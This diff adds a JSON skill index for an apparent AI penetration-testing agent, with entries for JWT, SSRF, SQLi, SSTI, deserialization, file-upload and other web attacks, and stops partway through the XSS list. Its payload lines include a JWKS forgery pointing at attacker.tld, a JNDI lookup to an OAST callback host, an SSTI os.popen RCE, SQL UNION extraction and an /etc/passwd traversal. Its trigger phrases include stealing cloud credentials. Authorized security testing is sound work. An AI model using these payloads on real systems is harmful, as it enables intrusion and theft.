@@ -1,0 +1,1319 @@
+{
+ "_meta": {
+  "imported": 20,
+  "merged": 16,
+  "new": 3,
+  "excluded": [
+   "ade_scoper"
+  ]
+ },
+ "enrich": {
+  "api_testing": {
+   "keywords": [
+    "api security",
+    "jwt",
+    "json web token",
+    "alg none",
+    "rs256 to hs256",
+    "jku",
+    "x5u",
+    "kid injection",
+    "jwt_tool",
+    "graphql-cop",
+    "clairvoyance",
+    "bola",
+    "idor",
+    "broken object level authorization",
+    "mass assignment",
+    "x-original-url",
+    "x-forwarded-for",
+    "http method override",
+    "api versioning",
+    "oauth redirect_uri"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance and Surface Mapping (Informational)",
+    "Phase 2: Exploitation",
+    "2.A JWT attacks",
+    "2.B GraphQL attacks",
+    "2.C REST 401/403 bypass",
+    "2.D BOLA / IDOR and mass assignment (quick checks)",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "kali_shell> jwt_tool <TOKEN>",
+    "kali_shell> jwt_tool <TOKEN> -M at",
+    "kali_shell> jwt_tool <TOKEN> -X a",
+    "execute_curl> -s https://target.tld/.well-known/jwks.json",
+    "kali_shell> jwt_tool <TOKEN> -X s -ju https://attacker.tld/.well-known/jwks.json",
+    "kali_shell> jwt_tool <TOKEN> -C -d /opt/wordlists/creds/passwords/sl-scraped-jwt-secrets.txt",
+    "kali_shell> jwt_tool <TOKEN> -T -S hs256 -p \"<secret>\" -pc role -pv admin",
+    "query { billingInvoice(id: \"gid://app/BillingInvoice/2\") { id amount customerEmail } }"
+   ],
+   "triggers": [
+    "\"Test the JWT for algorithm confusion and forge an admin token.\"",
+    "\"The GraphQL endpoint has introspection on, map it and find an IDOR mutation.\"",
+    "\"Bypass the 403 on `/api/admin` with header or path tricks.\"",
+    "\"Enumerate BOLA across `/api/users/{id}`.\"",
+    "\"Try mass assignment to set `role: admin` on the signup endpoint.\"",
+    "\"Find an older API version that skips the auth check.\""
+   ],
+   "boundaries": [
+    "vs. `mass_assignment` (community, @samugit83): this skill includes a mass-assignment quick check; the dedicated skill covers ownership takeover and billing tamp",
+    "vs. `cve_exploit` (built-in): a named CVE in a specific API product belongs to `cve_exploit` when the user gives the CVE ID.",
+    "**CVE handoff.** A named CVE in a specific API product belongs to `cve_exploit` when the user gives the CVE ID."
+   ],
+   "sources": [
+    "api_testing"
+   ]
+  },
+  "auth_session": {
+   "keywords": [
+    "authentication",
+    "session management",
+    "oauth2",
+    "openid connect",
+    "authorization code",
+    "pkce",
+    "state parameter",
+    "implicit flow",
+    "token leakage",
+    "session invalidation",
+    "logout",
+    "cookie flags",
+    "samesite",
+    "httponly",
+    "secure",
+    "mfa",
+    "2fa",
+    "otp",
+    "totp",
+    "backup codes"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance and Flow Mapping (Informational)",
+    "Phase 2: Exploitation",
+    "2.A OAuth / OIDC flow attacks",
+    "2.B Session management flaws",
+    "2.C MFA bypass",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "execute_curl> -s https://target.tld/.well-known/openid-configuration | jq .",
+    "execute_code> language=\"python\", code: \"\"\""
+   ],
+   "triggers": [
+    "\"Test the OAuth login for redirect_uri abuse and steal the authorization code.\"",
+    "\"Is the session fixed before login? Check for session fixation.\"",
+    "\"The session cookie is still valid after logout, confirm it.\"",
+    "\"Bypass the MFA step on this login.\"",
+    "\"Check whether the password-reset token is predictable or reusable.\"",
+    "\"The OIDC `state` parameter looks static, can it be used for login CSRF?\""
+   ],
+   "boundaries": [
+    "vs. `csrf` (built-in or other): classic CSRF forges a state-changing request using ambient cookies. This skill covers login CSRF and the session/OAuth `state` w",
+    "vs. `cve_exploit` (built-in): a named CVE in a specific identity product (an SSO server, an auth library) belongs to `cve_exploit` when the user gives the CVE I",
+    "**CVE handoff.** A named CVE in a specific identity product belongs to `cve_exploit` when the user gives the CVE ID."
+   ],
+   "sources": [
+    "auth_session_attacks"
+   ]
+  },
+  "bfla": {
+   "keywords": [
+    "function-level authz",
+    "vertical privilege escalation",
+    "admin endpoint bypass",
+    "role escalation",
+    "x-role header",
+    "x-user-id",
+    "gateway bypass",
+    "route shadowing",
+    "method override",
+    "x-http-method-override",
+    "_method",
+    "mutation auth",
+    "grpc reflection",
+    "websocket admin event",
+    "finalize job",
+    "approve job",
+    "refund authorization",
+    "impersonate",
+    "sudo endpoint."
+   ],
+   "steps": [],
+   "payloads": [
+    "ffuf -u https://target.tld/FUZZ \\",
+    "ffuf -u https://target.tld/api/FUZZ \\",
+    "# Web v2 vs legacy v1",
+    "# Introspection (often disabled on the public path, sometimes alive on the websocket transport)",
+    "import asyncio, json, websockets",
+    "clairvoyance -H \"Authorization: Bearer BASIC_ACTOR_TOKEN\" -o /tmp/schema.json https://target.tld/graphql",
+    "import grpc",
+    "execute_curl(\"POST\", \"https://target.tld/api/admin/users/123/promote\","
+   ],
+   "triggers": [
+    "Calling admin, staff, support, or moderator endpoints with a basic-user token or with no token",
+    "Invoking GraphQL mutations or gRPC methods that the UI hides or the gateway claims to block",
+    "Bypassing edge gateway checks by hitting the core service or an alternate transport directly",
+    "Tampering with X-User-Id / X-Role / X-Organization headers to flip the actor the backend believes it is serving",
+    "Replaying or finalizing background jobs (exports, refunds, approvals) that skip per-call authorization",
+    "Promoting a user, toggling a feature flag, voiding a payment, or changing a security setting without the entitlement"
+   ],
+   "boundaries": [
+    "**vs. community `idor_bola_exploitation`**: the IDOR/BOLA skill is the right home for two-account object swaps, cross-tenant identifier manipulation, and Relay-",
+    "PayloadsAllTheThings - Insecure Direct Object References (covers BFLA-adjacent patterns)"
+   ],
+   "sources": [
+    "bfla_exploitation"
+   ]
+  },
+  "idor_bola": {
+   "keywords": [
+    "broken access control",
+    "access control",
+    "authorization",
+    "privilege escalation",
+    "vertical escalation",
+    "horizontal escalation",
+    "forced browsing",
+    "forced browse",
+    "hidden endpoints",
+    "workflow bypass",
+    "process-step bypass",
+    "state bypass",
+    "role-based access control",
+    "rbac",
+    "least privilege",
+    "referer-based access control",
+    "client-side enforcement",
+    "multi-step flow",
+    "admin function exposure.",
+    "broken object level authorization",
+    "object level authz",
+    "ownership check",
+    "ownership bypass",
+    "multi-tenant",
+    "account swap",
+    "identifier manipulation",
+    "resource binding",
+    "relay node id",
+    "two-account swap."
+   ],
+   "steps": [
+    "Phase 1: Surface Enumeration and Boundary Mapping (Informational)",
+    "Phase 2: Exploitation",
+    "2.A Vertical escalation (low role reaching high-role functions)",
+    "2.B Horizontal escalation (peer-user data)",
+    "2.C Forced browsing and hidden-resource access",
+    "2.D Multi-step process and workflow-state bypass",
+    "2.E Client-side-only and header-based enforcement",
+    "Phase 3: Post-Exploitation",
+    "Phase 1: Reconnaissance (Informational)",
+    "Captured-traffic workflow (proxy_brain tools)",
+    "2.1 Horizontal Authorization (cross-account, same role)",
+    "2.2 Vertical Authorization (privilege escalation, secondary scope)",
+    "2.3 Context / Workflow Authorization (state bypass)",
+    "2.4 GraphQL Object-Level Authorization",
+    "2.5 Bulk, Batch, and Job Endpoints",
+    "2.6 File / Object Storage and Share Tokens",
+    "2.7 Bypass Variations to Try Before Calling It Safe",
+    "2.8 Race Condition on Reference Validation"
+   ],
+   "payloads": [
+    "execute_code> language=\"python\", code: \"\"\"",
+    "execute_curl> -X POST https://target.tld/checkout/confirm -H \"Cookie: session=<LOW>\" -d '{\"orderId\":\"<own_order>\"}'",
+    "-s -H \"Authorization: Bearer ${TOK_A}\" \"https://target.tld/api/users/me/objects?page=1&limit=50\"",
+    "echo \"VXNlcjo0NTY=\" | base64 -d",
+    "-u https://target.tld/api/items -m JSON -oJ /tmp/arjun_items.json --headers \"Authorization: Bearer ${TOK_A}\"",
+    "-s -H \"Authorization: Bearer ${TOK_B}\" \"https://target.tld/api/objects/<A_OBJECT_ID>\"",
+    "-s -X PATCH -H \"Authorization: Bearer ${TOK_B}\" -H \"Content-Type: application/json\" \\",
+    "-X PATCH -H \"Authorization: Bearer ${TOK_B}\" -H \"Content-Type: application/json-patch+json\" \\",
+    "import requests",
+    "-H \"X-Tenant-ID: <A_TENANT_ID>\" -H \"Authorization: Bearer ${TOK_B}\" \"https://target.tld/api/dashboard\""
+   ],
+   "triggers": [
+    "\"Audit this app for broken access control across all roles.\"",
+    "\"Map the privilege boundaries and find where a normal user reaches admin features.\"",
+    "\"Can a low-privilege user force-browse to the hidden reporting pages?\"",
+    "\"Is the checkout step enforced, or can I skip straight to the confirmation state?\"",
+    "\"The menu hides admin links client-side, is the enforcement actually server-side?\"",
+    "\"Compare what role A and role B can reach and report every gap.\"",
+    "\"Test for IDOR / BOLA on the API\"",
+    "\"Can user B read user A's invoices / orders / messages / files / jobs?\"",
+    "\"Check tenant isolation between organizations\"",
+    "\"Privilege escalation from low-priv user to admin without password attacks\"",
+    "\"Bypass the workflow and finalize an order without paying\"",
+    "\"Swap object IDs / Relay node IDs in GraphQL\""
+   ],
+   "boundaries": [
+    "vs. `idor_bola_exploitation` (community, @samugit83): that is the dedicated object-level playbook (two-identity swap across REST/GraphQL/batch/job/storage). Whe",
+    "vs. `auth_session_attacks` (community): that covers authentication and sessions (who you are proven to be). This skill assumes the user is already authenticated",
+    "vs. `cve_exploit` (built-in): a named authorization-bypass CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID.",
+    "**CVE handoff.** A named authorization-bypass CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID.",
+    "`sql_injection` covers SQL grammar fuzzing, UNION/timing payloads, sqlmap. This skill never injects SQL.",
+    "`xss` covers JavaScript payload delivery to victim browsers. This skill never crafts JS sinks.",
+    "`ssrf` covers forcing the server to fetch attacker or internal URLs. This skill never abuses URL parameters as a fetcher.",
+    "`rce` covers code/command/template/deserialization execution on the server. This skill never targets a shell.",
+    "`path_traversal` covers escaping a filesystem path with `../`, PHP wrappers, or LFI to RCE chains. This skill changes valid object identifiers in valid endpoint",
+    "`brute_force_credential_guess` covers password cracking and credential spray. This skill assumes identities are already provided."
+   ],
+   "sources": [
+    "broken_access_control",
+    "idor_bola_exploitation"
+   ]
+  },
+  "deserialization": {
+   "keywords": [
+    "insecure deserialization",
+    "deserialization gadget",
+    "unserialize",
+    "objectinputstream",
+    "readobject",
+    "marshalsec",
+    "phpggc",
+    "phar",
+    "phar polyglot",
+    "pickle exploit",
+    "yaml.unsafe_load",
+    "marshal.load",
+    "binaryformatter",
+    "losformatter",
+    "viewstate",
+    "__viewstate",
+    "netdatacontractserializer",
+    "json.net typenamehandling",
+    "fastjson autotype",
+    "jackson polymorphic typing",
+    "snakeyaml untrusted yaml",
+    "hessian",
+    "kryo"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance (Informational)",
+    "Captured-traffic workflow (proxy_brain tools)",
+    "Phase 2: Exploitation",
+    "2.A Java (ObjectInputStream / readObject)",
+    "2.B PHP (unserialize / PHAR)",
+    "2.C Python (pickle / PyYAML / numpy / jsonpickle)",
+    "2.D .NET (BinaryFormatter / LosFormatter / ViewState / JSON.NET)",
+    "2.E Ruby (Marshal / YAML / Rails secret_key_base)",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "execute_curl url=\"https://target.tld/\" method=\"HEAD\" return_headers=true",
+    "execute_code language=\"python\" code=\"\"\"",
+    "kali_shell command=\"interactsh-client -v -o /tmp/oast-RUN.log &\"",
+    "kali_shell command=\"ysoserial URLDNS 'http://canary.<OAST_ID>.oast.fun/' > /tmp/urldns.bin\"",
+    "kali_shell command=\"ysoserial 2>&1 | head -60\"",
+    "execute_curl url=\"https://target.tld/\" headers='{\"X-Api-Version\":\"${jndi:ldap://jndi.<OAST_ID>.oast.fun/x}\"}'",
+    "kali_shell command=\"phpggc -l | head -40\"",
+    "kali_shell command=\"ruby -ryaml -e 'puts YAML.dump(...)' > /tmp/payload.yml\""
+   ],
+   "triggers": [
+    "\"Forge a CommonsCollections gadget for the /api/import endpoint that takes base64 ObjectInputStream\"",
+    "\"The PHP app stores the session in a cookie that round-trips through unserialize, build a phpggc chain\"",
+    "\"Land RCE through this pickle blob the worker pulls off the queue\"",
+    "\"ASP.NET ViewState has no MAC, mint a TextFormattingRunProperties payload\"",
+    "\"Ruby on Rails secret_key_base leaked, sign a Marshal cookie\"",
+    "\"Drop a PHAR polyglot through the avatar uploader so a later file_exists() triggers it\""
+   ],
+   "boundaries": [],
+   "sources": [
+    "insecure_deserialization"
+   ]
+  },
+  "file_upload": {
+   "keywords": [
+    "insecure upload",
+    "web shell upload",
+    ".htaccess drop",
+    ".user.ini",
+    "web.config upload",
+    "multipart upload",
+    "avatar bypass",
+    "image upload bypass",
+    "magic bytes",
+    "gif89a polyglot",
+    "zip slip",
+    "zip bomb",
+    "archive traversal upload",
+    "imagemagick exploit",
+    "mvg svg exploit",
+    "ghostscript escape",
+    "exiftool injection",
+    "eicar",
+    "presigned s3 upload",
+    "presigned put",
+    "s3 acl bypass",
+    "content-disposition inline",
+    "php2shell",
+    "cve-2026-109618",
+    "cve-2026-109619",
+    "session.upload_progress",
+    "php_session_upload_progress",
+    "rfc1867",
+    "upload progress",
+    "use-after-free",
+    "uaf",
+    "ext",
+    "session",
+    "zend_call_function",
+    "php-fpm",
+    "mod_php",
+    "frankenphp",
+    "exposure check",
+    "affected version",
+    "mitigation verification."
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance (Informational)",
+    "Phase 2: Exploitation",
+    "2.1 Server-side execution via web shell drop",
+    "2.2 Extension allowlist bypass",
+    "2.3 Magic-byte and polyglot crafting",
+    "2.4 Config drops (Apache, PHP-FPM, IIS, .NET)",
+    "2.5 Stored XSS via SVG and HTML",
+    "2.6 Toolchain exploits (ImageMagick, GraphicsMagick, Ghostscript, ExifTool)",
+    "2.7 Archive ingest -- zip slip, symlinks, zip bombs",
+    "2.8 Presigned cloud-storage abuse",
+    "2.9 Resumable / chunked / late-finalize swaps",
+    "2.10 Filename and path tricks",
+    "2.11 Processing race -- access before scan",
+    "2.12 Header-driven render abuse",
+    "Phase 1: Fingerprint and Affected-Range Verdict (Informational)",
+    "Phase 2: Exposure Corroboration and Mitigation Verification",
+    "Phase 3: Reporting and Remediation"
+   ],
+   "payloads": [
+    "MATCH (e:Endpoint) WHERE e.project_id = $project_id",
+    "MATCH (p:Parameter) WHERE p.project_id = $project_id",
+    "# 1x1 PNG baseline",
+    "# GET the served URL and capture the headers that decide browser behaviour",
+    "curl -sk \"https://<target>/api/sign-upload?filename=test.png&contentType=image/png\" \\",
+    "jq -r '.fields, .url, .key' /tmp/presign.txt 2>/dev/null || cat /tmp/presign.txt",
+    "interactsh-client -v -o /tmp/upload-oast-RUN.log &",
+    "# PHP one-liner shell (use only if the storage path is served by PHP)",
+    "execute_curl> -sI https://target.tld/index.php",
+    "execute_httpx> -u https://target.tld/ -sc -title -server -td -fr -silent -j",
+    "execute_curl> -s -i -c - -b \"PHPSESSID=exposurecheck0001\" \\"
+   ],
+   "triggers": [
+    "Drop a PHP / ASP / JSP / .NET shell through an avatar, document, or attachment endpoint and reach it back",
+    "Land stored XSS via SVG, HTML, or a sniffed file served inline",
+    "Bypass extension or MIME allowlists with double extensions, mixed case, magic-byte spoofing, polyglot files, or null-byte tricks",
+    "Coerce ImageMagick, GraphicsMagick, Ghostscript, or ExifTool conversion paths into shell or file disclosure",
+    "Smuggle privileged config files (`.htaccess`, `.user.ini`, `web.config`, `.env`) into a writable directory served by the same handler",
+    "Walk archive ingest with zip-slip entries, symlinks-in-zip, password-protected archives that skip AV, or zip bombs",
+    "\"Is this server affected by CVE-2026-109618 / CVE-2026-109619 (php2shell)?\"",
+    "\"Check whether this PHP box is vulnerable to the session upload-progress RCE.\"",
+    "\"We applied `session.upload_progress.enabled = Off`, confirm the host is no longer exposed.\"",
+    "\"Triage our PHP fleet for the php2shell advisory and tell me what to patch.\"",
+    "\"Did the ModSecurity / WAF rule for `PHP_SESSION_UPLOAD_PROGRESS` take effect?\"",
+    "vs. `cve_exploit` (built-in): `cve_exploit` is the generic \"exploit this named CVE\" path. This skill is a focused, non-weaponising exposure + mitigation playboo"
+   ],
+   "boundaries": [
+    "**vs. built-in `rce`**: rce covers command injection, eval sinks, OGNL/SpEL, template injection, and named CVEs. Pick this skill when the entry point is a multi"
+   ],
+   "sources": [
+    "insecure_file_uploads",
+    "php2shell_upload_progress"
+   ]
+  },
+  "mass_assignment": {
+   "keywords": [
+    "autobinding",
+    "model binding",
+    "parameter binding",
+    "parameter pollution write",
+    "over-posting",
+    "privileged field injection",
+    "role escalation via api",
+    "isadmin field",
+    "ownerid swap",
+    "tenant switch",
+    "fillable bypass",
+    "strong parameters bypass",
+    "accepts_nested_attributes",
+    "writable nested serializer",
+    "prisma overpost",
+    "mongoose overpost",
+    "graphql input mutation",
+    "json patch escalation",
+    "merge patch escalation",
+    "batch overpost"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance (Informational)",
+    "Captured-traffic workflow (proxy_brain tools)",
+    "Phase 2: Exploitation",
+    "2.1 Inline privileged-field injection (JSON)",
+    "2.2 Ownership / tenancy hijack",
+    "2.3 Feature-gate and quota tampering",
+    "2.4 Shape variants against shape-blind validators",
+    "2.5 Content-Type rotation",
+    "2.6 Patch-shaped payloads",
+    "2.7 GraphQL mutation overposting",
+    "2.8 Bulk / batch insertion",
+    "2.9 Race-window normalization",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "MATCH (e:Endpoint)",
+    "MATCH (e:Endpoint) WHERE e.project_id = $project_id",
+    "MATCH (p:Parameter) WHERE p.project_id = $project_id",
+    "arjun -u https://<target>/api/users/me -m POST -oJ /tmp/arjun_user_post.json --stable",
+    "curl -sk -X GET \"https://<target>/api/users/me\" \\",
+    "curl -sk -X PATCH \"https://<target>/api/users/me\" \\",
+    "# execute_code",
+    "curl -sk -X POST \"https://<target>/api/projects\" \\"
+   ],
+   "triggers": [
+    "Flipping a non-admin account to admin / staff / superuser via fields like `role`, `roles[]`, `isAdmin`, `permissions`, `verified`, `emailVerified` on signup or ",
+    "Hijacking objects across tenants by tampering with `userId`, `ownerId`, `accountId`, `organizationId`, `tenantId`, `workspaceId` on create or update payloads",
+    "Bypassing paywalls, quotas, or feature gates by injecting `plan`, `tier`, `premium`, `features`, `flags`, `seatCount`, `usageLimit`, `creditBalance`, `betaAcces",
+    "Manipulating billing state (`price`, `amount`, `currency`, `prorate`, `trialEnd`, `nextInvoice`) where the server trusts the client value instead of recomputing",
+    "Smuggling forbidden attributes through writable nested objects, JSON Patch / JSON Merge Patch documents, GraphQL input objects, batch arrays, or alternate Conte",
+    "Probing whether a binder accepts duplicate keys, dot/bracket nested paths (`profile.role`, `settings[roles][]`), or shape-shifted variants the validator never s"
+   ],
+   "boundaries": [],
+   "sources": [
+    "mass_assignment"
+   ]
+  },
+  "path_traversal": {
+   "keywords": [
+    "local file inclusion",
+    "arbitrary file read",
+    "arbitrary file write",
+    "dot-dot-slash",
+    "..",
+    "..%2f",
+    "..%5c",
+    "%2e%2e",
+    "double encoding",
+    "php:",
+    "filter",
+    "input",
+    "data:",
+    "expect:",
+    "zip:",
+    "phar:",
+    "log poisoning",
+    "etc",
+    "passwd",
+    "web.config"
+   ],
+   "steps": [
+    "Phase 1: Discovery and Confirmation (Informational)",
+    "Phase 2: Exploitation",
+    "2.A Encoding and filter-bypass ladder",
+    "2.B Sensitive-file read",
+    "2.C PHP and scheme wrappers (PHP stacks)",
+    "2.D LFI to RCE",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "execute_curl> -s \"https://target.tld/download?file=../../../../etc/passwd\""
+   ],
+   "triggers": [
+    "\"Test the `file`/`download` parameter for path traversal.\"",
+    "\"Read /etc/passwd through this document viewer.\"",
+    "\"Bypass the filter that strips `../` from the template parameter.\"",
+    "\"The include uses a user-controlled filename, chain LFI to RCE.\"",
+    "\"Use php://filter to exfiltrate the app source.\"",
+    "\"The export path parameter looks like it writes a file, test for arbitrary write.\""
+   ],
+   "boundaries": [
+    "vs. `cve_exploit` (built-in): a named traversal/LFI CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID.",
+    "**CVE handoff.** A named traversal/LFI CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID."
+   ],
+   "sources": [
+    "path_traversal"
+   ]
+  },
+  "request_smuggling": {
+   "keywords": [
+    "http request smuggling",
+    "connection desync",
+    "te.te",
+    "cl.cl",
+    "content-length",
+    "transfer-encoding",
+    "chunked",
+    "http",
+    "2 downgrade",
+    "h2.te",
+    "request tunneling",
+    "response queue poisoning",
+    "request hijacking",
+    "cache poisoning",
+    "front-end back-end discrepancy",
+    "smuggler",
+    "h2csmuggler",
+    "turbo intruder."
+   ],
+   "steps": [
+    "Phase 1: Detection and Confirmation (Informational)",
+    "Phase 2: Exploitation",
+    "2.A Front-end control bypass",
+    "2.B Response queue poisoning / request hijacking",
+    "2.C Cache poisoning via desync",
+    "2.D Request tunneling to internal endpoints",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "-u https://target.tld -sc -title -server -td -silent -j -include-response-header",
+    "execute_code> language=\"python\", code: \"\"\"",
+    "kali_shell> smuggler.py -u https://target.tld/search"
+   ],
+   "triggers": [
+    "\"Test this CDN-fronted app for HTTP request smuggling.\"",
+    "\"Confirm a CL.TE desync and poison the response queue.\"",
+    "\"The target speaks HTTP/2, check for H2.CL downgrade smuggling.\"",
+    "\"Chain the desync to steal another user's request.\"",
+    "\"Use the smuggling primitive to bypass the front-end access control on /admin.\"",
+    "\"Turn the desync into a web cache poisoning attack.\""
+   ],
+   "boundaries": [
+    "vs. `web_cache_poisoning` (chat skill / other): cache poisoning via unkeyed inputs (headers, parameters) that a single server reflects into a cached response is",
+    "vs. `cve_exploit` (built-in): a named smuggling CVE in a specific proxy or server version belongs to `cve_exploit` when the user gives the CVE ID.",
+    "**CVE handoff.** A named smuggling CVE in a specific proxy or server version belongs to `cve_exploit` when the user gives the CVE ID. This skill stays on discov"
+   ],
+   "sources": [
+    "request_smuggling"
+   ]
+  },
+  "sqli": {
+   "keywords": [
+    "sql injection",
+    "sqlmap",
+    "union select",
+    "boolean-based blind",
+    "time-based blind",
+    "error-based",
+    "out-of-band sqli",
+    "oast sqli",
+    "stacked queries",
+    "second-order injection",
+    "waf bypass",
+    "' or 1=1--",
+    "sleep",
+    "pg_sleep",
+    "waitfor delay",
+    "dbms_pipe",
+    "extractvalue",
+    "updatexml",
+    "load_file",
+    "into outfile",
+    "xp_cmdshell",
+    "information_schema",
+    "mysql"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance and Confirmation (Informational)",
+    "Phase 2: Exploitation",
+    "2.A UNION-based extraction (fastest when output reflects)",
+    "2.B Boolean-based blind extraction",
+    "2.C Time-based blind extraction",
+    "2.D Out-of-band (OAST) extraction",
+    "2.E Automated assist (sqlmap)",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "-u https://target.tld -sc -title -server -td -silent -j",
+    "-u https://target.tld/path -m GET -oJ /tmp/arjun_get.json",
+    "-s -o /dev/null -w \"%{http_code} %{size_download} %{time_total}\\n\" \"https://target.tld/path?id=1' AND '1'='1\"",
+    "' ORDER BY 1-- -   (increase until error)",
+    "' UNION SELECT NULL,'redamon',NULL-- -",
+    "' UNION SELECT NULL,group_concat(table_name),NULL FROM information_schema.tables WHERE table_schema=database()-- -",
+    "execute_code> language=\"python\", code: \"\"\"",
+    "kali_shell> interactsh-client -v -o /tmp/oast-RUN.log"
+   ],
+   "triggers": [
+    "\"Confirm the SQLi on the `id` parameter and dump the users table.\"",
+    "\"sqlmap says not injectable but the error looks like MySQL, can you go manual?\"",
+    "\"Extract the admin password hash through a blind time-based injection.\"",
+    "\"Bypass the WAF that is blocking `UNION SELECT`.\"",
+    "\"Test this GraphQL/JSON field for SQL injection.\"",
+    "\"There is a second-order injection in the username field, chain it.\""
+   ],
+   "boundaries": [
+    "vs. `api_testing` (community): `api_testing` covers JWT, GraphQL authz, and 403 bypass as its primary surface and only mentions SQLi as a transport (a GraphQL f",
+    "vs. `cve_exploit` (built-in): a named SQLi CVE in a specific product (for example a vulnerable plugin) belongs to `cve_exploit` when the user asks for the CVE b",
+    "**CVE handoff.** A named SQLi CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID. This skill stays on discovery and manual weapon"
+   ],
+   "sources": [
+    "sqli_exploitation"
+   ]
+  },
+  "ssrf": {
+   "keywords": [
+    "server-side request forgery",
+    "out-of-band",
+    "oast",
+    "interactsh",
+    "cloud metadata",
+    "169.254.169.254",
+    "imdsv2",
+    "instance metadata",
+    "metadata.google.internal",
+    "azure imds",
+    "blind ssrf",
+    "internal port scan",
+    "dns rebinding",
+    "gopher",
+    "dict",
+    "file scheme",
+    "redirect bypass",
+    "allowlist bypass",
+    "url fetch",
+    "link preview",
+    "import from url."
+   ],
+   "steps": [
+    "Phase 1: Discovery and Confirmation (Informational)",
+    "Phase 2: Exploitation",
+    "2.A Cloud metadata theft (highest impact, check first on cloud targets)",
+    "2.B Internal network reach and port scanning",
+    "2.C Filter and allowlist bypass",
+    "2.D Protocol smuggling (gopher, dict, file)",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "kali_shell> interactsh-client -v -o /tmp/oast-RUN.log",
+    "execute_code> language=\"python\", code: \"\"\""
+   ],
+   "triggers": [
+    "\"Test the webhook/callback URL field for SSRF.\"",
+    "\"The image-import parameter fetches a remote URL, can it hit internal services?\"",
+    "\"Steal the AWS instance credentials through this SSRF.\"",
+    "\"Bypass the SSRF filter that only allows the app's own domain.\"",
+    "\"Turn the blind SSRF into an internal port scan.\"",
+    "\"Use gopher to reach the internal Redis from this SSRF.\""
+   ],
+   "boundaries": [
+    "vs. `cve_exploit` (built-in): a named SSRF CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID.",
+    "**CVE handoff.** A named SSRF CVE in a specific product belongs to `cve_exploit` when the user gives the CVE ID. This skill stays on discovery and manual weapon"
+   ],
+   "sources": [
+    "ssrf_exploitation"
+   ]
+  },
+  "ssti": {
+   "keywords": [
+    "server-side template injection",
+    "sandbox escape",
+    "jinja2",
+    "thymeleaf",
+    "smarty",
+    "mako",
+    "pebble",
+    "handlebars",
+    "ejs",
+    "pug",
+    "dotliquid",
+    "{{7*7}}",
+    "${7*7}",
+    "<%= 7*7 %>",
+    "#{7*7}",
+    "*{7*7}",
+    "__class__",
+    "__mro__"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance and Engine Fingerprinting (Informational)",
+    "Phase 2: Exploitation",
+    "2.A Jinja2 (Flask / Django-Jinja / Ansible templates)",
+    "2.B Twig (Symfony / Drupal / Craft / OctoberCMS)",
+    "2.C Freemarker (Spring, Liferay, Confluence, Atlassian stack)",
+    "2.D Velocity (older Java stacks, Apache Solr, Confluence)",
+    "2.E EJS / Pug / Handlebars / Nunjucks (Node.js)",
+    "2.F Thymeleaf (Spring Boot)",
+    "2.G Smarty (PHP, legacy)",
+    "2.H Mako (Pylons / older Pyramid)",
+    "2.I Pebble, Liquid, ERB, Razor (.NET), DotLiquid",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "-u https://target.tld -sc -title -server -td -fr -silent -j",
+    "-u https://target.tld/path -m GET -oJ /tmp/arjun_get.json",
+    "paramspider -d target.tld",
+    "${{<%[%'\"}}%\\",
+    "-s -o /dev/null -w \"%{http_code}\\n\" \"https://target.tld/path?inj=$%7B%7B%3C%25%5B%25%27%22%7D%7D%25%5C\"",
+    "{{ ''.__class__.__mro__[1].__subclasses__() }}",
+    "--data-urlencode \"inj={{ ''.__class__.__mro__[1].__subclasses__() }}\" https://target.tld/path",
+    "{{ cycler.__init__.__globals__.os.popen('id').read() }}"
+   ],
+   "triggers": [
+    "\"Test for SSTI on the bulk-email preview field.\"",
+    "\"Find template injection in the report generator.\"",
+    "\"We see `{{7*7}}` rendering as 49 on the contact form, can you escalate?\"",
+    "\"Escape the Jinja2 sandbox in this Flask app.\"",
+    "\"Confirm Freemarker / Velocity / Thymeleaf SSTI and pop a shell.\"",
+    "\"Trigger SSTI via the user-controlled error template.\""
+   ],
+   "boundaries": [
+    "vs. `cve_exploit`: a known CVE in a templating library (for example CVE-2022-22954 Spring Cloud Gateway SpEL, CVE-2019-3396 Confluence Widget Connector, CVE-201",
+    "`execute_code` for hand-rolled per-engine payload sweeps (Pug, Handlebars, Nunjucks, Razor, Thymeleaf view-name confusion) where neither `sstimap` nor `tplmap` ",
+    "**Tool fallback ladder**: `sstimap` first (covers Jinja2, Twig, Freemarker, Velocity, Mako, Tornado, Pebble), `tplmap` second (adds Smarty and stronger Velocity"
+   ],
+   "sources": [
+    "ssti"
+   ]
+  },
+  "xss": {
+   "keywords": [
+    "cross-site scripting",
+    "reflected xss",
+    "stored xss",
+    "blind xss",
+    "mutation xss",
+    "mxss",
+    "dompurify bypass",
+    "csp bypass",
+    "waf bypass",
+    "onload",
+    "onfocus",
+    "<svg>",
+    "<img src=x>",
+    "javascript:` uri",
+    "innerhtml",
+    "document.write",
+    "location.hash",
+    "postmessage",
+    "dalfox",
+    "interactsh",
+    "polyglot"
+   ],
+   "steps": [
+    "Phase 1: Reconnaissance and Context Analysis (Informational)",
+    "Phase 2: Exploitation",
+    "2.A Context-matched base payloads",
+    "2.B WAF bypass ladder",
+    "2.C Mutation XSS (mXSS) against sanitizers",
+    "2.D CSP bypass",
+    "2.E Framework template injection (client-side)",
+    "2.F Blind XSS (fires in a context you cannot see)",
+    "Phase 3: Post-Exploitation"
+   ],
+   "payloads": [
+    "-u https://target.tld -sc -title -server -td -silent -j -include-response-header",
+    "-u https://target.tld/path -m GET -oJ /tmp/arjun.json",
